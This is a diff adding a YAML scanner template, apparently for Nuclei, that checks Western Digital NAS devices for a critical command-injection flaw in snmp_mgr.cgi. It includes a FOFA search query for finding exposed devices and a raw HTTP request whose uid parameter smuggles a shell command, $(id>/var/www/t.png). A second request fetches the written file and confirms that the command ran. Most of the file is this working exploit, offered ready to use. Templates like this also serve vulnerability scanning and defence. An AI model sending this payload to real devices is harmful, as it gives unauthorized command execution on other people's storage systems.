@@ -1,0 +1,25 @@
+id: westerndigital-nas-snmp-mgr-cgi-rce
+info:
+  name: 西部数码(西数) NAS snmp_mgr.cgi 命令执行
+  author: Tjpan
+  severity: critical
+  metadata:
+    fofa-query: 'body="_PROJECT_MODEL_ID_YOSEMITE " && body="_PROJECT_MODEL_ID_LIGHTNING "'
+http:
+  - raw:
+      - |
+        GET /cgi-bin/snmp_mgr.cgi?cmd=cgi_SNMPv3_delete_one_record&uid=%24(id%3E/var/www/t.png) HTTP/1.1
+        Host: {{Hostname}}
+        User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36
+        Connection: close
+
+      - |
+        GET /t.png HTTP/1.1
+        Host: {{Hostname}}
+        User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36
+        Connection: close
+
+    matchers:
+      - type: dsl
+        dsl:
+          - "contains(body,'uid=') || contains(body,'gid=')"
